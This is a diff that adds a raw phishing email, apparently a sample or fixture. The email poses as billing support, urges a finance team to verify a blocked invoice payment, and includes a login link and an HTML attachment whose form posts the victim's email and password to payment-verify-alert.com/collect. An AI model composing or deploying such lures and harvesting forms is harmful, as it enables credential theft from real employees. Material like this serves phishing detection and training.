@@ -1,0 +1,38 @@
+From: Billing Support <billing@payment-verify-alert.com>
+To: finance@company.local
+Subject: Urgent invoice payment verification required
+Date: Sat, 23 May 2026 10:25:00 +0530
+Message-ID: <invoice-attachment-005@payment-verify-alert.com>
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary="INVOICEBOUNDARY"
+
+--INVOICEBOUNDARY
+Content-Type: text/plain; charset=UTF-8
+
+Hello Finance Team,
+
+Your invoice payment is blocked and requires immediate verification.
+Open the attached secure invoice and sign in with your company email to authenticate the payment.
+
+Backup verification portal:
+http://payment-verify-alert.com/invoice/login?email=finance@company.local
+
+Regards,
+Billing Support
+
+--INVOICEBOUNDARY
+Content-Type: text/html; name="secure_invoice.html"
+Content-Disposition: attachment; filename="secure_invoice.html"
+
+<html>
+  <body>
+    <h2>Secure Invoice Portal</h2>
+    <form action="http://payment-verify-alert.com/collect" method="post">
+      <input name="email" value="finance@company.local">
+      <input name="password" type="password">
+      <button>Verify Payment</button>
+    </form>
+  </body>
+</html>
+
+--INVOICEBOUNDARY--
